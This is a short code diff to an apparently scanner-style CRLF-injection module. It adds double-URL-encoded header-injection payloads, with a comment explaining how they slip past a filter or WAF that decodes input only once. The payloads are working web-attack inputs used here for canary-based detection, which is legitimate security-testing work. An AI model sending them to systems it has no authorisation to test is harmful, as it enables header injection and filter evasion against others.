@@ -60,6 +60,13 @@ class CRLFModule(BaseModule):
             f"%0d%0a%0d%0a<h1>ghostrecon_crlf</h1>",
             f"%0a{canary}:true",
             f"\\r\\n{canary}:true",
+            # Double URL-encoding — bypasses a naive filter/WAF/proxy layer
+            # that decodes the value exactly once (stripping %0d%0a) before
+            # handing it to application code that decodes it AGAIN itself
+            # (common when a reverse proxy and the app both do their own
+            # single-pass decode of what looks like the same raw value).
+            f"%250d%250a{canary}:true",
+            f"%25%30%64%25%30%61{canary}:true",  # fully re-encoded %0d%0a, one layer deeper
         ]
 
         endpoints = [self.base_url] + self.ctx.get("endpoints", [])[:20]
